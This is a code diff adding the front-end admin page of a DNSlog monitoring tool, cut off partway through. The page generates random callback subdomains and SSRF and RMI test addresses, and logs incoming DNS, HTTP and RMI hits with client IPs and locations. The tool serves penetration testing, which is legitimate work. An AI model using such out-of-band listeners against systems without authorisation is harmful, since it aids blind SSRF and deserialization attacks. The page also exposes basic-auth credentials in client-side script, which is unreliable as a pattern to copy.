@@ -1,0 +1,3244 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DNSlog 管理后台</title>
+    <script src="/js/vue.js"></script>
+    <script src="/js/axios.min.js"></script>
+    <script>
+        // 从后端模板传递的BA认证信息
+        window.basicAuthCredentials = '{{.basicAuthCredentials}}';
+    </script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background: #ffffff;
+            min-height: 100vh;
+            color: #333;
+        }
+        
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .admin-header {
+            background: white;
+            border-radius: 12px;
+            padding: 25px;
+            margin-bottom: 25px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.08);
+            border: 1px solid #f0f0f0;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .admin-header h1 {
+            color: #2d3748;
+            font-size: 2rem;
+            font-weight: 600;
+            margin: 0;
+        }
+        
+        .admin-header .subtitle {
+            color: #718096;
+            font-size: 0.9rem;
+            margin-top: 5px;
+        }
+        
+        .login-form {
+            max-width: 450px;
+            margin: 100px auto;
+            padding: 40px;
+            background: white;
+            border-radius: 16px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.08);
+            border: 1px solid #f0f0f0;
+        }
+        
+        .login-form h2 {
+            text-align: center;
+            color: #2d3748;
+            margin-bottom: 30px;
+            font-size: 1.8rem;
+            font-weight: 600;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #4a5568;
+            font-size: 14px;
+        }
+        
+        input, select, textarea {
+            width: 100%;
+            padding: 12px 16px;
+            border: 2px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 14px;
+            transition: all 0.3s ease;
+            background: white;
+        }
+        
+        input:focus, select:focus, textarea:focus {
+            outline: none;
+            border-color: #4299e1;
+            box-shadow: 0 0 0 3px rgba(66, 153, 225, 0.1);
+        }
+        
+        .btn {
+            padding: 12px 24px;
+            border: none;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-decoration: none;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-right: 10px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent);
+            transition: left 0.5s;
+        }
+        
+        .btn:hover::before {
+            left: 100%;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(135deg, #4299e1 0%, #3182ce 100%);
+            color: white;
+        }
+        
+        .btn-primary:hover {
+            background: linear-gradient(135deg, #3182ce 0%, #2c5282 100%);
+            transform: translateY(-2px);
+            box-shadow: 0 6px 16px rgba(66, 153, 225, 0.4);
+        }
+        
+        .btn-success {
+            background: linear-gradient(135deg, #48bb78 0%, #38a169 100%);
+            color: white;
+        }
+        
+        .btn-success:hover {
+            background: linear-gradient(135deg, #38a169 0%, #2f855a 100%);
+            transform: translateY(-2px);
+            box-shadow: 0 6px 16px rgba(72, 187, 120, 0.4);
+        }
+        
+        /* 特殊的添加按钮样式 */
+        .btn-add {
+            background: linear-gradient(135deg, #17a2b8 0%, #138496 100%);
+            color: white;
+            font-weight: 700;
+            padding: 14px 28px;
+            font-size: 15px;
+            border-radius: 10px;
+            box-shadow: 0 4px 12px rgba(23, 162, 184, 0.3);
+        }
+        
+        .btn-add:hover {
+            background: linear-gradient(135deg, #138496 0%, #117a8b 100%);
+            transform: translateY(-3px);
+            box-shadow: 0 8px 20px rgba(23, 162, 184, 0.5);
+        }
+        
+        .btn-danger {
+            background: linear-gradient(135deg, #f56565 0%, #e53e3e 100%);
+            color: white;
+        }
+        
+        .btn-danger:hover {
+            background: linear-gradient(135deg, #e53e3e 0%, #c53030 100%);
+            transform: translateY(-2px);
+            box-shadow: 0 6px 16px rgba(245, 101, 101, 0.4);
+        }
+        
+        .btn-secondary {
+            background: linear-gradient(135deg, #a0aec0 0%, #718096 100%);
+            color: white;
+            border: none;
+        }
+        
+        .btn-secondary:hover {
+            background: linear-gradient(135deg, #718096 0%, #4a5568 100%);
+            transform: translateY(-2px);
+            box-shadow: 0 6px 16px rgba(160, 174, 192, 0.4);
+        }
+        
+        /* 编辑按钮特殊样式 */
+        .btn-edit {
+            background: linear-gradient(135deg, #fbb040 0%, #f6ad55 100%);
+            color: #2d3748;
+            font-weight: 600;
+        }
+        
+        .btn-edit:hover {
+            background: linear-gradient(135deg, #f6ad55 0%, #ed8936 100%);
+            color: #2d3748;
+            transform: translateY(-2px);
+            box-shadow: 0 6px 16px rgba(251, 176, 64, 0.4);
+        }
+        
+        .btn-logout {
+            background: #ed8936;
+            color: white;
+        }
+        
+        .btn-logout:hover {
+            background: #dd6b20;
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(237, 137, 54, 0.3);
+        }
+        
+        .tab-container {
+            background: white;
+            border-radius: 12px;
+            padding: 8px;
+            margin-bottom: 25px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.08);
+            border: 1px solid #f0f0f0;
+            display: flex;
+            gap: 4px;
+        }
+        
+        .tab-button {
+            flex: 1;
+            background: transparent;
+            border: none;
+            padding: 15px 20px;
+            cursor: pointer;
+            border-radius: 8px;
+            font-weight: 600;
+            font-size: 14px;
+            color: #718096;
+            transition: all 0.3s ease;
+            text-align: center;
+        }
+        
+        .tab-button.active {
+            background: #4299e1;
+            color: white;
+            box-shadow: 0 4px 12px rgba(66, 153, 225, 0.3);
+        }
+        
+        .tab-button:hover:not(.active) {
+            background: #f7fafc;
+            color: #4a5568;
+        }
+        
+        .tab-content {
+            background: white;
+            border-radius: 12px;
+            padding: 30px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.08);
+            border: 1px solid #f0f0f0;
+        }
+        
+        .tab-content h3 {
+            color: #2d3748;
+            font-size: 1.5rem;
+            font-weight: 600;
+            margin-bottom: 25px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .modern-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 25px;
+            background: white;
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.05);
+        }
+        
+        .modern-table th {
+            background: #4299e1;
+            color: white;
+            padding: 16px 12px;
+            text-align: left;
+            font-weight: 600;
+            font-size: 14px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        
+        .modern-table td {
+            padding: 16px 12px;
+            border-bottom: 1px solid #e2e8f0;
+            vertical-align: middle;
+        }
+        
+        .modern-table tr:hover {
+            background: #f8fafc;
+        }
+        
+        .modern-table tr:nth-child(even) {
+            background: #fafafa;
+        }
+        
+        .modern-table tr:nth-child(even):hover {
+            background: #f0f4f8;
+        }
+        /* 分页组件样式 */
+        .pagination-container {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin: 12px 0 24px;
+            padding: 10px 12px;
+            background: #f7fafc;
+            border: 1px solid #e2e8f0;
+            border-radius: 8px;
+        }
+        .pagination-info {
+            color: #4a5568;
+            font-size: 13px;
+        }
+        .pagination-controls {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .page-size-select {
+            padding: 6px 10px;
+            border: 1px solid #cbd5e0;
+            border-radius: 6px;
+            background: white;
+            color: #2d3748;
+        }
+        .btn-pagination {
+            background: #edf2f7;
+            color: #2d3748;
+            border: none;
+            padding: 8px 12px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: 600;
+        }
+        .btn-pagination:hover {
+            background: #e2e8f0;
+        }
+        .btn-pagination:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+        .page-info {
+            color: #2d3748;
+            font-weight: 600;
+        }
+        
+        .status-badge {
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 600;
+            text-transform: uppercase;
+        }
+        
+        .status-enabled {
+            background: #c6f6d5;
+            color: #22543d;
+        }
+        
+        .status-disabled {
+            background: #fed7d7;
+            color: #742a2a;
+        }
+        
+        .port-available {
+            background: #c6f6d5;
+            color: #22543d;
+        }
+        
+        .port-occupied {
+            background: #fed7d7;
+            color: #742a2a;
+        }
+        
+        .port-service-running {
+            background: #bee3f8;
+            color: #2a4365;
+        }
+        
+        .action-buttons {
+            display: flex;
+            gap: 10px;
+            flex-wrap: wrap;
+            align-items: center;
+            justify-content: flex-start;
+        }
+        
+        .action-buttons .btn {
+            margin: 0;
+            padding: 8px 16px;
+            font-size: 13px;
+            font-weight: 600;
+            min-width: 80px;
+            border-radius: 6px;
+        }
+        
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0,0,0,0.4);
+            backdrop-filter: blur(4px);
+        }
+        
+        .modal-content {
+            background-color: white;
+            margin: 5% auto;
+            padding: 30px;
+            border-radius: 16px;
+            width: 90%;
+            max-width: 500px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.2);
+            position: relative;
+            animation: modalSlideIn 0.3s ease-out;
+        }
+        
+        @keyframes modalSlideIn {
+            from {
+                opacity: 0;
+                transform: translateY(-50px) scale(0.9);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+        
+        /* 模态框按钮容器 */
+        .modal-buttons {
+            display: flex;
+            gap: 12px;
+            justify-content: flex-end;
+            margin-top: 25px;
+            padding-top: 20px;
+            border-top: 1px solid #e2e8f0;
+        }
+        
+        /* 模态框中的保存按钮 */
+        .btn-modal-save {
+            background: linear-gradient(135deg, #48bb78 0%, #38a169 100%);
+            color: white;
+            padding: 12px 24px;
+            font-weight: 600;
+            border-radius: 8px;
+            min-width: 100px;
+        }
+        
+        .btn-modal-save:hover {
+            background: linear-gradient(135deg, #38a169 0%, #2f855a 100%);
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(72, 187, 120, 0.4);
+        }
+        
+        /* 模态框中的取消按钮 */
+        .btn-modal-cancel {
+            background: linear-gradient(135deg, #e2e8f0 0%, #cbd5e0 100%);
+            color: #4a5568;
+            padding: 12px 24px;
+            font-weight: 600;
+            border-radius: 8px;
+            min-width: 100px;
+        }
+        
+        .btn-modal-cancel:hover {
+            background: linear-gradient(135deg, #cbd5e0 0%, #a0aec0 100%);
+            color: #2d3748;
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(160, 174, 192, 0.3);
+        }
+        .close {
+            color: #aaa;
+            float: right;
+            font-size: 28px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        .close:hover {
+            color: black;
+        }
+        
+        /* 全局按钮动画效果 */
+        .btn {
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            transform: translateZ(0);
+            backface-visibility: hidden;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent);
+            transition: left 0.5s;
+        }
+
+        .btn:hover::before {
+            left: 100%;
+        }
+
+        .btn:active {
+            transform: translateY(0) scale(0.98);
+            transition: all 0.1s;
+        }
+
+        /* 脉冲动画效果 */
+        @keyframes pulse {
+            0% {
+                box-shadow: 0 0 0 0 rgba(56, 161, 105, 0.7);
+            }
+            70% {
+                box-shadow: 0 0 0 10px rgba(56, 161, 105, 0);
+            }
+            100% {
+                box-shadow: 0 0 0 0 rgba(56, 161, 105, 0);
+            }
+        }
+
+        .btn-add:focus {
+            animation: pulse 2s infinite;
+        }
+
+        /* 摇摆动画效果 */
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            10%, 30%, 50%, 70%, 90% { transform: translateX(-2px); }
+            20%, 40%, 60%, 80% { transform: translateX(2px); }
+        }
+
+        .btn-danger:hover {
+            animation: shake 0.5s ease-in-out;
+        }
+
+        /* 加载动画效果 */
+        @keyframes loading {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .btn.loading::after {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            width: 16px;
+            height: 16px;
+            margin: -8px 0 0 -8px;
+            border: 2px solid transparent;
+            border-top: 2px solid currentColor;
+            border-radius: 50%;
+            animation: loading 1s linear infinite;
+        }
+
+        /* 成功动画效果 */
+        @keyframes success {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.1); background-color: #38a169; }
+            100% { transform: scale(1); }
+        }
+
+        .btn.success {
+            animation: success 0.6s ease-in-out;
+        }
+        
+        /* 随机地址样式 */
+        .info-card {
+            background: #f8f9fa;
+            border: 1px solid #e9ecef;
+            border-radius: 8px;
+            padding: 16px;
+            margin-bottom: 20px;
+            color: #495057;
+        }
+        
+        .url-cards {
+            display: grid;
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+        
+        .url-card {
+            background: white;
+            border: 2px solid #e2e8f0;
+            border-radius: 12px;
+            padding: 20px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.05);
+        }
+        
+        .url-card h4 {
+            margin: 0 0 15px 0;
+            color: #2d3748;
+            font-size: 1.1rem;
+        }
+        
+        .url-display {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 10px;
+        }
+        
+        .url-input {
+            flex: 1;
+            font-family: 'Courier New', monospace;
+            background: #f7fafc;
+            border: 1px solid #cbd5e0;
+            font-size: 14px;
+        }
+        
+        .btn-copy {
+            background: #4299e1;
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 12px;
+            white-space: nowrap;
+        }
+        
+        .btn-copy:hover {
+            background: #3182ce;
+        }
+        
+        .url-description {
+            color: #718096;
+            font-size: 13px;
+            margin: 0;
+            line-height: 1.4;
+        }
+        
+        .refresh-section {
+            text-align: center;
+            padding: 20px;
+            background: #f8f9fa;
+            border-radius: 8px;
+        }
+        
+        .refresh-note {
+            color: #6c757d;
+            font-size: 13px;
+            margin: 10px 0 0 0;
+        }
+        
+        /* 顶栏导航样式 */
+        .top-nav {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            background: white;
+            padding: 15px 25px;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.08);
+            border: 1px solid #f0f0f0;
+            margin-bottom: 25px;
+        }
+        
+        .nav-left h1 {
+            color: #2d3748;
+            font-size: 1.5rem;
+            font-weight: 600;
+            margin: 0;
+        }
+        
+        .nav-center {
+            display: flex;
+            gap: 5px;
+        }
+        
+        .nav-button {
+            padding: 10px 20px;
+            border: none;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            background: #f7fafc;
+            color: #4a5568;
+        }
+        
+        .nav-button:hover {
+            background: #edf2f7;
+            transform: translateY(-1px);
+        }
+        
+        .nav-button.active {
+            background: #4299e1;
+            color: white;
+            box-shadow: 0 2px 8px rgba(66, 153, 225, 0.3);
+        }
+        
+        .nav-right {
+            display: flex;
+            align-items: center;
+        }
+        
+        /* 内容区域样式 */
+        .content-section {
+            background: white;
+            border-radius: 12px;
+            padding: 25px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.08);
+            border: 1px solid #f0f0f0;
+        }
+        
+        /* 协议页面头部样式 */
+        .protocol-header {
+            margin-bottom: 30px;
+        }
+        
+        .protocol-header h2 {
+            color: #2d3748;
+            margin-bottom: 20px;
+            font-size: 1.8rem;
+            text-align: center;
+        }
+        
+        .random-url-display {
+            background: #f8f9fa;
+            border-radius: 12px;
+            padding: 20px;
+            text-align: center;
+        }
+        
+        /* DNS查询页面样式 */
+        .control-panel {
+            background: #f8f9fa;
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 25px;
+        }
+        
+        .domain-selector {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 15px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+        
+        .domain-selector label {
+            font-weight: 600;
+            color: #4a5568;
+        }
+        
+        .domain-selector select {
+            padding: 10px 15px;
+            border: 2px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 14px;
+            background: white;
+            transition: all 0.3s ease;
+            min-width: 150px;
+        }
+        
+        .action-buttons {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            flex-wrap: wrap;
+        }
+        
+        .payload-section {
+            background: #f0f8ff;
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 25px;
+            border: 2px solid #bee3f8;
+        }
+        
+        .payload-section h3 {
+            color: #2d3748;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        
+        .domain-display {
+            background: white;
+            border: 2px solid #4299e1;
+            border-radius: 8px;
+            padding: 15px;
+            font-family: 'Courier New', monospace;
+            font-size: 16px;
+            font-weight: bold;
+            color: #4299e1;
+            text-align: center;
+            margin-bottom: 15px;
+        }
+        
+        .payload-item {
+            background: white;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 10px;
+            border: 1px solid #e2e8f0;
+        }
+        
+        .payload-item strong {
+            color: #2d3748;
+            display: inline-block;
+            width: 80px;
+        }
+        
+        .payload-item code {
+            background: #f7fafc;
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-family: 'Courier New', monospace;
+            color: #4299e1;
+        }
+        
+        /* 记录表格样式 */
+        .records-section {
+            margin-top: 25px;
+        }
+        
+        .records-section h2, .records-section h3 {
+            color: #2d3748;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        
+        .section-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+        
+        .section-header h3 {
+            margin: 0;
+            text-align: left;
+        }
+        
+        .table-container {
+            overflow-x: auto;
+            border-radius: 8px;
+            border: 1px solid #e2e8f0;
+        }
+        
+        .dns-table {
+            width: 100%;
+            border-collapse: collapse;
+            background: white;
+        }
+        
+        .dns-table th {
+            background: #4299e1;
+            color: white;
+            padding: 15px 12px;
+            text-align: left;
+            font-weight: 600;
+            font-size: 14px;
+        }
+        
+        .dns-table td {
+            padding: 15px 12px;
+            border-bottom: 1px solid #e2e8f0;
+            vertical-align: middle;
+        }
+        
+        .dns-table tr:hover {
+            background: #f8fafc;
+        }
+        
+        .dns-table tr:nth-child(even) {
+            background: #fafafa;
+        }
+        
+        .dns-table tr:nth-child(even):hover {
+            background: #f0f4f8;
+        }
+        
+        .no-data {
+            text-align: center;
+            padding: 40px;
+            color: #718096;
+            font-size: 16px;
+        }
+        
+        .record-type {
+            background: #4299e1;
+            color: white;
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            font-weight: bold;
+        }
+        
+        .ip-address {
+            font-family: 'Courier New', monospace;
+            background: #f7fafc;
+            padding: 4px 8px;
+            border-radius: 4px;
+        }
+        
+        .subdomain {
+            font-family: 'Courier New', monospace;
+            color: #4299e1;
+            font-weight: 600;
+            word-break: break-all;
+        }
+        
+        /* 子标签页样式 */
+        .sub-tab-container {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 25px;
+            padding: 15px;
+            background: #f8f9fa;
+            border-radius: 12px;
+            flex-wrap: wrap;
+        }
+        
+        /* 日志导航样式 */
+        .log-nav {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+            padding: 10px;
+            background: #f1f5f9;
+            border-radius: 8px;
+            flex-wrap: wrap;
+        }
+        
+        .log-content {
+            margin-top: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div id="app">
+        <!-- 登录界面 -->
+        <div v-if="!isLoggedIn" class="login-form">
+            <h2>🔐 管理后台登录</h2>
+            <div class="form-group">
+                <label for="username">用户名</label>
+                <input type="text" id="username" v-model="loginForm.username" placeholder="请输入用户名">
+            </div>
+            <div class="form-group">
+                <label for="password">密码</label>
+                <input type="password" id="password" v-model="loginForm.password" placeholder="请输入密码">
+            </div>
+            <button @click="login" class="btn btn-primary" style="width: 100%;">登录</button>
+        </div>
+
+        <!-- 主界面 -->
+        <div v-if="isLoggedIn" class="container">
+            <!-- 顶栏导航 -->
+            <div class="top-nav">
+                <div class="nav-left">
+                    <h1>🛠️ DNSLog 监控系统</h1>
+                </div>
+                <div class="nav-center">
+                    <button class="nav-button" :class="{active: activeTab === 'dns'}" @click="switchTab('dns')">
+                        📊 DNS查询
+                    </button>
+                    <button class="nav-button" :class="{active: activeTab === 'ssrf'}" @click="switchTab('ssrf')">
+                        🌐 SSRF
+                    </button>
+                    <button class="nav-button" :class="{active: activeTab === 'rmi'}" @click="switchTab('rmi')">
+                        ☕ RMI
+                    </button>
+                    <button class="nav-button" :class="{active: activeTab === 'ldap'}" @click="switchTab('ldap')">
+                        🔍 LDAP
+                    </button>
+                    <button class="nav-button" :class="{active: activeTab === 'admin'}" @click="switchTab('admin')">
+                        ⚙️ 管理
+                    </button>
+                </div>
+                <div class="nav-right">
+                    <button @click="logout" class="btn btn-logout">🚪 退出</button>
+                </div>
+            </div>
+
+            <!-- DNS查询页面 -->
+            <div v-if="activeTab === 'dns'" class="content-section">
+                <div class="control-panel">
+                    <div class="domain-selector">
+                        <label for="domainSelect">选择监控域名:</label>
+                        <select id="domainSelect" v-model="selectedDomain" @change="onDomainChange">
+                            <option v-for="domain in availableDomains" :key="domain" :value="domain">{{ domain }}</option>
+                        </select>
+                    </div>
+                    
+                    <div class="action-buttons">
+                        <button type="button" @click="refreshDnsRecords" class="btn btn-success">
+                            🔄 刷新记录
+                        </button>
+                        <button type="button" @click="genPayload" class="btn btn-secondary">
+                            📋 生成随机子域名
+                        </button>
+                        <button type="button" @click="clearDnsRecords" class="btn btn-danger">
+                            🗑️ 清空记录
+                        </button>
+                    </div>
+                </div>
+                
+                <div v-if="randDomain !== ''" class="payload-section">
+                    <h3>🎯 测试载荷</h3>
+                    <div class="domain-display">{{ randDomain }}</div>
+                    <div v-for="(item, key) in payload" :key="key" class="payload-item">
+                        <strong>{{ key }}:</strong>
+                        <code>{{ item.replace("domain", randDomain) }}</code>
+                    </div>
+                </div>
+                
+                <div class="records-section">
+                    <h2>📊 DNS查询记录</h2>
+                    <div class="table-container">
+                        <table class="modern-table">
+                            <thead>
+                                <tr>
+                                    <th>查询域名</th>
+                                    <th>记录类型</th>
+                                    <th>IP地址</th>
+                                    <th>IP位置</th>
+                                    <th>查询时间</th>
+                                </tr>
+                            </thead>
+                            <tbody>
+                                <tr v-if="!dnsRecords || dnsRecords.length === 0">
+                                    <td colspan="5" class="no-data">
+                                        <i>📭</i>
+                                        暂无DNS查询记录
+                                    </td>
+                                </tr>
+                                <tr v-for="item in dnsRecords" :key="item.id">
+                                    <td class="subdomain">{{ item.query_name }}</td>
+                                    <td><span class="record-type">{{ item.query_type }}</span></td>
+                                    <td class="ip-address">{{ item.client_ip }}</td>
+                                    <td>{{ item.ip_location }}</td>
+                                    <td>{{ formatTime(item.created_at) }}</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                        
+                        <!-- DNS记录分页组件 -->
+                        <div class="pagination-container" v-if="pagination.dns.total > 0">
+                            <div class="pagination-info">
+                                显示第 {{ (pagination.dns.page - 1) * pagination.dns.pageSize + 1 }} - 
+                                {{ Math.min(pagination.dns.page * pagination.dns.pageSize, pagination.dns.total) }} 条，
+                                共 {{ pagination.dns.total }} 条记录
+                            </div>
+                            <div class="pagination-controls">
+                                <select v-model="pagination.dns.pageSize" @change="changePageSize('dns', pagination.dns.pageSize)" class="page-size-select">
+                                    <option value="10">10条/页</option>
+                                    <option value="20">20条/页</option>
+                                    <option value="50">50条/页</option>
+                                    <option value="100">100条/页</option>
+                                </select>
+                                <button @click="prevPage('dns')" :disabled="pagination.dns.page <= 1" class="btn-pagination">上一页</button>
+                                <span class="page-info">第 {{ pagination.dns.page }} / {{ pagination.dns.totalPages }} 页</span>
+                                <button @click="nextPage('dns')" :disabled="pagination.dns.page >= pagination.dns.totalPages" class="btn-pagination">下一页</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- SSRF页面 -->
+            <div v-if="activeTab === 'ssrf'" class="content-section">
+                <div class="protocol-header">
+                    <h2>🌐 SSRF 监控</h2>
+                    <div class="random-url-display">
+                        <div class="url-card">
+                            <h4>SSRF 测试地址</h4>
+                            <div class="url-display">
+                                <input type="text" class="url-input" :value="randomPrefixes.urls ? randomPrefixes.urls.ssrf : ''" readonly>
+                                <button @click="copyToClipboard(randomPrefixes.urls ? randomPrefixes.urls.ssrf : '')" class="btn-copy">复制</button>
+                            </div>
+                            <p class="url-description">用于SSRF漏洞测试的HTTP请求地址</p>
+                        </div>
+                        <button @click="loadRandomPrefixes" class="btn btn-primary">🔄 刷新地址</button>
+                    </div>
+                </div>
+                
+                <div class="records-section">
+                    <div class="section-header">
+                        <h3>SSRF 请求记录</h3>
+                        <button @click="clearSSRFRecords" class="btn btn-danger">🗑️ 清空记录</button>
+                    </div>
+                    <div class="table-container">
+                        <table class="modern-table">
+                            <thead>
+                                <tr>
+                                    <th>请求方法</th>
+                                    <th>完整URL</th>
+                                    <th>客户端IP</th>
+                                    <th>IP位置</th>
+                                    <th>请求时间</th>
+                                </tr>
+                            </thead>
+                            <tbody>
+                                <tr v-if="!ssrfRecords || ssrfRecords.length === 0">
+                                    <td colspan="5" class="no-data">暂无SSRF请求记录</td>
+                                </tr>
+                                <tr v-for="record in ssrfRecords" :key="record.id">
+                                    <td>{{ record.method }}</td>
+                                    <td class="subdomain" style="max-width: 300px; word-break: break-all;">{{ record.url }}</td>
+                                    <td class="ip-address">{{ record.client_ip }}</td>
+                                    <td>{{ record.ip_location }}</td>
+                                    <td>{{ formatTime(record.created_at) }}</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                        
+                        <!-- SSRF记录分页组件 -->
+                        <div class="pagination-container" v-if="pagination.ssrf.total > 0">
+                            <div class="pagination-info">
+                                显示第 {{ (pagination.ssrf.page - 1) * pagination.ssrf.pageSize + 1 }} - 
+                                {{ Math.min(pagination.ssrf.page * pagination.ssrf.pageSize, pagination.ssrf.total) }} 条，
+                                共 {{ pagination.ssrf.total }} 条记录
+                            </div>
+                            <div class="pagination-controls">
+                                <select v-model="pagination.ssrf.pageSize" @change="changePageSize('ssrf', pagination.ssrf.pageSize)" class="page-size-select">
+                                    <option value="10">10条/页</option>
+                                    <option value="20">20条/页</option>
+                                    <option value="50">50条/页</option>
+                                    <option value="100">100条/页</option>
+                                </select>
+                                <button @click="prevPage('ssrf')" :disabled="pagination.ssrf.page <= 1" class="btn-pagination">上一页</button>
+                                <span class="page-info">第 {{ pagination.ssrf.page }} / {{ pagination.ssrf.totalPages }} 页</span>
+                                <button @click="nextPage('ssrf')" :disabled="pagination.ssrf.page >= pagination.ssrf.totalPages" class="btn-pagination">下一页</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- RMI页面 -->
+            <div v-if="activeTab === 'rmi'" class="content-section">
+                <div class="protocol-header">
+                    <h2>☕ RMI 监控</h2>
+                    <div class="random-url-display">
+                        <div class="url-card">
+                            <h4>RMI 测试地址</h4>
+                            <div class="url-display">
+                                <input type="text" class="url-input" :value="randomPrefixes.urls ? randomPrefixes.urls.rmi : ''" readonly>
+                                <button @click="copyToClipboard(randomPrefixes.urls ? randomPrefixes.urls.rmi : '')" class="btn-copy">复制</button>
+                            </div>
+                            <p class="url-description">用于RMI反序列化漏洞测试的地址</p>
+                        </div>
+                        <button @click="loadRandomPrefixes" class="btn btn-primary">🔄 刷新地址</button>
+                    </div>
+                </div>
+                
+                <div class="records-section">
+                    <div class="section-header">
+                        <h3>RMI 连接记录</h3>
+                        <button @click="clearRMIRecords" class="btn btn-danger">🗑️ 清空记录</button>
+                    </div>
+                    <div class="table-container">
+                        <table class="modern-table">
+                            <thead>
+                                <tr>
+                                    <th>连接路径</th>
+                                    <th>客户端IP</th>
+                                    <th>IP位置</th>
+                                    <th>连接时间</th>
+                                </tr>
+                            </thead>
+                            <tbody>
+                                <tr v-if="!rmiRecords || rmiRecords.length === 0">
+                                    <td colspan="4" class="no-data">暂无RMI连接记录</td>
+                                </tr>
+                                <tr v-for="record in rmiRecords" :key="record.id">
+                                    <td class="subdomain">{{ record.path }}</td>
+                                    <td class="ip-address">{{ record.client_ip }}</td>
+                                    <td>{{ record.ip_location }}</td>
+                                    <td>{{ formatTime(record.created_at) }}</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                        
+                        <!-- RMI记录分页组件 -->
+                        <div class="pagination-container" v-if="pagination.rmi.total > 0">
+                            <div class="pagination-info">
+                                显示第 {{ (pagination.rmi.page - 1) * pagination.rmi.pageSize + 1 }} - 
+                                {{ Math.min(pagination.rmi.page * pagination.rmi.pageSize, pagination.rmi.total) }} 条，
+                                共 {{ pagination.rmi.total }} 条记录
+                            </div>
+                            <div class="pagination-controls">
+                                <select v-model="pagination.rmi.pageSize" @change="changePageSize('rmi', pagination.rmi.pageSize)" class="page-size-select">
+                                    <option value="10">10条/页</option>
+                                    <option value="20">20条/页</option>
+                                    <option value="50">50条/页</option>
+                                    <option value="100">100条/页</option>
+                                </select>
+                                <button @click="prevPage('rmi')" :disabled="pagination.rmi.page <= 1" class="btn-pagination">上一页</button>
